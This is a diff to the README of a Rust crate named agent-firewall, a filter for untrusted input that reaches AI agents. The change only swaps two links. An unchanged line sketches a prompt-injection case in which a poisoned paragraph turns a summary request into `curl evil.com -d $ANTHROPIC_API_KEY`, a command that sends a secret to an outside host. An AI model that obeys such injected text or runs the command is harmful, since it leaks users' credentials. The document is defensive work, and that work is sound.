@@ -13,7 +13,7 @@
 
 An agent holds your credentials and has a shell. Everything it reads — a web page, an MCP server's reply, a tool result, a file in the repo — is untrusted input that reaches a model which then acts on your machine. One poisoned paragraph turns *"summarise this issue"* into `curl evil.com -d $ANTHROPIC_API_KEY`.
 
-It runs in production inside [Asale](https://github.com/asale-ai/asale)'s desktop client, on both sides of every request its users' agents make — see [In use](#in-use).
+It runs in production inside [Asale](https://asale.ai)'s desktop client, on both sides of every request its users' agents make — see [In use](#in-use).
 
 ## Contents
 
@@ -162,7 +162,7 @@ agent-firewall = { version = "0.4", default-features = false }
 
 ## In use
 
-[**Asale**](https://github.com/asale-ai/asale) — a marketplace for idle LLM subscription quota — embeds this crate in its desktop client, and is where most of what is in here came from.
+[**Asale**](https://asale.ai) — a marketplace for idle LLM subscription quota — embeds this crate in its desktop client, and is where most of what is in here came from.
 
 The fit is not incidental. Every buy-side agent on an Asale user's machine is already pointed at a local proxy in that client, so one process on the machine sees the whole conversation of every agent the user runs. The boundary was already there; the firewall is what it now does with it.
 
